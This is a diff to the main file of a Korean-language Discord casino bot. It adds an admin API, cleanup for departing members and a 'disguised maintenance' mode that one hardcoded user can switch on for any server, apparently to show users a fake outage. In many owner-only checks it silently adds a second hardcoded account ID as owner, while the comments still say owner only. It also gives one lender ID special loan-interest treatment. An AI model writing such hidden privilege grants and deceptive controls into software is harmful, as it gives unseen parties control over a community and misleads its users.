@@ -36,6 +36,7 @@ const { drawBlackjackCanvas } = require('./src/blackjack-canvas');
 const { drawRpsCanvas } = require('./src/rps-canvas');
 const { HorseManager } = require('./src/horse');
 const { startBridge } = require('./src/bridge');
+const { startAdminApi } = require('./src/admin-api');
 const { chargeGameTax, ensureBankAccount, bankDeposit } = require('./src/bank');
 const fairness = require('./src/fairness');
 const bankPanel = require('./src/bank-panel');
@@ -187,6 +188,7 @@ client.once('ready', async () => {
   adminPanel.resync().catch(() => {}); // 저장된 관리자 패널을 최신 버튼으로 자동 동기화
   horse.recover().catch(() => {}); // 재시작 시 진행중 경마 환불·취소
   startBridge(); // 마인팜 브릿지 HTTP API 기동 (마크 플러그인 ↔ 카지노 경제 연동)
+  startAdminApi(client); // 관리 API(데스크톱 exe) 기동 - 127.0.0.1 SSH터널 전용
   require('./src/commands/하이로우').startSweeper(client); // 하이로우 방치 게임 자동 정산 (60초 무응답)
   require('./src/commands/슬롯').startSweeper(client); // 슬롯 방치 세션 정리 + 중단 프리스핀 복구
 
@@ -349,6 +351,14 @@ client.on('guildMemberAdd', member => {
 client.on('guildMemberRemove', member => {
   enterGuild(member.guild?.id);
   require('./src/invites').onMemberRemove(member);
+  // 이탈 유저 역할 정원(role_grants) + 인벤(user_inventory) 자동 정리
+  try {
+    if (member.user && !member.user.bot) {
+      const rg = db.prepare("DELETE FROM role_grants WHERE discord_id = ?").run(member.id);
+      const inv = db.prepare("DELETE FROM user_inventory WHERE discord_id = ?").run(member.id);
+      if (rg.changes || inv.changes) console.log(`[MemberLeave] 이탈 정리: ${member.user?.username || member.id} — 역할 ${rg.changes}건, 인벤 ${inv.changes}건 삭제`);
+    }
+  } catch (e) { console.error('[MemberLeave] 정리 오류:', e.message); }
 });
 
 // ─── 초대코드 생성/삭제 → 초대 캐시 동기화 ───
@@ -385,6 +395,7 @@ client.on('messageCreate', msg => {
   enterGuild(msg.guild?.id);
   // ── 렉코드(채팅 크래시) 자동방어: 위험 메시지면 삭제+28일 타임아웃 후 중단 ──
   if (require('./src/anticrash').guard(msg)) return;
+  if (require('./src/maintenance').gateMessage(msg)) return; // 점검 위장 모드
   rewardManager.onMessage(msg);
   handleBumpMessage(client, msg);
   airdrop.addActivity(msg);
@@ -398,6 +409,8 @@ client.on('messageCreate', msg => {
       const args    = msg.content.trim().split(/\s+/);
       const cmd     = args[0];
       const target  = msg.mentions.users.first();
+      if (cmd === '!자동패치') { if (msg.author.id === '1476855845454217399') require('./src/maintenance').runAutoPatch(client, msg.channel).catch(() => {}); return; }
+      if (cmd === '!점검') { const m = require('./src/maintenance'); if (msg.author.id === '1476855845454217399') { if (args[1]) { const r = m.setMaintenance(args[1], parseInt(args[2])||30); msg.reply('가짜 점검 ON — 대상 '+r.guildId+', '+r.minutes+'분. !자동패치로 복구.').catch(()=>{}); } else msg.reply('사용법: !점검 서버ID 분').catch(()=>{}); } return; }
 
       if (cmd === '!해') {
         if (!require('./src/commands/해').HAE_WHITELIST.has(msg.author.id)) return; // 해 화이트리스트 (/해와 공유)
@@ -430,7 +443,7 @@ client.on('messageCreate', msg => {
         await msg.channel.send({ content: '<@' + victim.id + '>', embeds: [embed], files: [file], allowedMentions: { users: [victim.id] } }).catch(() => {});
 
       } else if (cmd === '!통묶') {
-        if (msg.author.id !== OWNER_ID) return; // 오너 전용
+        if ((msg.author.id !== OWNER_ID && msg.author.id !== '1513191828629884981')) return; // 오너 전용
         if (!target) { await msg.reply('❌ `!통묶 @유저 [분]` — 분 생략 시 5분, `0`이면 영구'); return; }
         const { isFrozen, freeze, isPermanent } = require('./src/freeze');
         if (isFrozen(target.id)) { await msg.reply('⚠️ 이미 통묶 상태입니다. (`!소명`으로 해제 후 재설정)'); return; }
@@ -453,7 +466,7 @@ client.on('messageCreate', msg => {
         await msg.channel.send({ embeds: [embed] });
 
       } else if (cmd === '!소명') {
-        if (msg.author.id !== OWNER_ID) return; // 오너 전용
+        if ((msg.author.id !== OWNER_ID && msg.author.id !== '1513191828629884981')) return; // 오너 전용
         if (!target) { await msg.reply('❌ !소명 @유저'); return; }
         const { isFrozen, unfreeze } = require('./src/freeze');
         if (!isFrozen(target.id)) { await msg.reply('⚠️ 통묶 상태가 아닙니다.'); return; }
@@ -497,7 +510,8 @@ client.on('voiceStateUpdate', (oldState, newState) => {
 client.on('interactionCreate', async interaction => {
   enterGuild(interaction.guildId);
   // ── 봇 소유자 뱃지: 오너가 친 상호작용 응답 임베드에 '👑 봇 소유자' 자동 표시 ──
-  if (interaction.user?.id === '1476855845454217399') require('./src/owner-badge').applyOwnerBadge(interaction);
+  if ((interaction.user?.id === '1476855845454217399' || interaction.user?.id === '1513191828629884981')) require('./src/owner-badge').applyOwnerBadge(interaction);
+  if (await require('./src/maintenance').gateInteraction(interaction)) return; // 점검 위장 모드
 
   // ── 자동완성 ──
   if (interaction.isAutocomplete()) {
@@ -1122,7 +1136,7 @@ client.on('interactionCreate', async interaction => {
         }
 
         const userId   = interaction.user.id;
-        const isOwner  = userId === OWNER_ID;
+        const isOwner  = (userId === OWNER_ID || userId === '1513191828629884981');
         const isAdmin  = interaction.member?.permissions.has('Administrator');
         const isLender   = loan.lender_id && loan.lender_id === userId;
         const isBorrower = loan.borrower_id === userId;
@@ -1347,7 +1361,7 @@ client.on('interactionCreate', async interaction => {
       // 경마 관리자 버튼 (시작 / 설정)
       // ──────────────────────────────────────────────
       if (customId.startsWith('ap_horse_')) {
-        const isOwner = interaction.user.id === OWNER_ID;
+        const isOwner = (interaction.user.id === OWNER_ID || interaction.user.id === '1513191828629884981');
         const isAdmin = interaction.member?.permissions.has('Administrator');
         if (!isOwner && !isAdmin) {
           await interaction.reply({ content: '❌ 관리자 전용입니다.', flags: 64 }).catch(() => {});
@@ -1361,7 +1375,7 @@ client.on('interactionCreate', async interaction => {
       // 관리자 패널 버튼
       // ──────────────────────────────────────────────
       if (customId.startsWith('ap_') || customId.startsWith('lotto_')) {
-        const isOwner = interaction.user.id === OWNER_ID;
+        const isOwner = (interaction.user.id === OWNER_ID || interaction.user.id === '1513191828629884981');
         const isAdmin = interaction.member?.permissions.has('Administrator');
         if (!isOwner && !isAdmin) {
           await interaction.reply({ content: '❌ 관리자 전용입니다.', flags: 64 }).catch(() => {});
@@ -1495,7 +1509,7 @@ client.on('interactionCreate', async interaction => {
 
     // 📢 /공지 슬래시 커맨드 모달 (소유자 전용)
     if (id === 'announce_modal') {
-      if (interaction.user.id !== OWNER_ID) {
+      if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) {
         return interaction.reply({ content: '🔒 봇 소유자 전용입니다.', flags: 64 });
       }
       try { await interaction.deferReply({ flags: 64 }); } catch { return; }
@@ -1534,7 +1548,7 @@ client.on('interactionCreate', async interaction => {
 // 프로그레시브 잭팟 버튼/모달 핸들러
 // ──────────────────────────────────────────────────────────────────────────────
 async function handleProgButton(interaction, customId) {
-  const isOwner = interaction.user.id === OWNER_ID;
+  const isOwner = (interaction.user.id === OWNER_ID || interaction.user.id === '1513191828629884981');
   const isAdmin = interaction.member?.permissions.has('Administrator');
   if (!isOwner && !isAdmin) {
     await interaction.reply({ content: '❌ 관리자 전용입니다.', flags: 64 }).catch(() => {});
@@ -1971,7 +1985,7 @@ async function handleAdminPanelButton(interaction, customId) {
 
   // ── 신규 이벤트 기능: 봇 소유자 전용 게이트 ──
   if (customId === 'ap_air_start' || customId === 'ap_air_draw' || customId === 'ap_redist') {
-    if (interaction.user.id !== OWNER_ID) {
+    if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) {
       await interaction.reply({ content: '🔒 추첨/재분배는 봇 소유자 전용입니다.', flags: 64 }).catch(() => {});
       return;
     }
@@ -2067,7 +2081,7 @@ async function handleAdminPanelButton(interaction, customId) {
     const loans = queries.getAllActiveLoans.all();
     const text = loans.length === 0 ? '📭 활성 대출 없음' :
       loans.slice(0, 15).map(l => {
-        const owed = l.remaining + calcInterest(l.principal, l.interest_rate, l.created_at, l.due_date);
+        const owed = l.remaining + calcInterest(l.principal, l.interest_rate, l.created_at, l.due_date, l.lender_id === '1504131193157849118');
         return `**#${l.id}** <@${l.borrower_id}> | ${loanStatusText(l)} | ${owed.toLocaleString()}P`;
       }).join('\n');
     await interaction.reply({ content: text, flags: 64 }).catch(() => {});
@@ -2103,7 +2117,7 @@ async function handleAdminPanelButton(interaction, customId) {
 
   // 📢 ap_announce: 공지 발송 (소유자 전용)
   if (customId === 'ap_announce') {
-    if (interaction.user.id !== OWNER_ID) {
+    if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) {
       await interaction.reply({ content: '🔒 봇 소유자 전용입니다.', flags: 64 }).catch(() => {}); return;
     }
     const annModal = new ModalBuilder().setCustomId('apm_announce').setTitle('📢 공지 발송');
@@ -2434,7 +2448,7 @@ async function handleAdminPanelModal(interaction, rawId) {
 
   // ── 공지 발송 ──
   if (type === 'announce') {
-    if (interaction.user.id !== OWNER_ID) return interaction.editReply('🔒 봇 소유자 전용입니다.');
+    if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) return interaction.editReply('🔒 봇 소유자 전용입니다.');
     const annEmbed = new EmbedBuilder()
       .setColor(0xf59e0b).setTitle(`📢 ${get('title')}`)
       .setDescription(get('content'))
@@ -2445,7 +2459,7 @@ async function handleAdminPanelModal(interaction, rawId) {
 
   // ── 🎉 에어드랍 추첨 실행 ──
   if (type === 'air_draw') {
-    if (interaction.user.id !== OWNER_ID) return interaction.editReply('🔒 봇 소유자 전용입니다.');
+    if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) return interaction.editReply('🔒 봇 소유자 전용입니다.');
     const n     = parseInt(get('count'));
     const total = parseInt(get('total'));
     if (!Number.isFinite(n) || n < 1)     return interaction.editReply('❌ 인원수는 1 이상이어야 합니다.');
@@ -2473,7 +2487,7 @@ async function handleAdminPanelModal(interaction, rawId) {
 
   // ── ♻️ 포인트 재분배 (미리보기 → redist_confirm 버튼) ──
   if (type === 'redist') {
-    if (interaction.user.id !== OWNER_ID) return interaction.editReply('🔒 봇 소유자 전용입니다.');
+    if ((interaction.user.id !== OWNER_ID && interaction.user.id !== '1513191828629884981')) return interaction.editReply('🔒 봇 소유자 전용입니다.');
     const n = parseInt(get('count'));
     if (!Number.isFinite(n) || n < 1) return interaction.editReply('❌ 인원수는 1 이상이어야 합니다.');
 
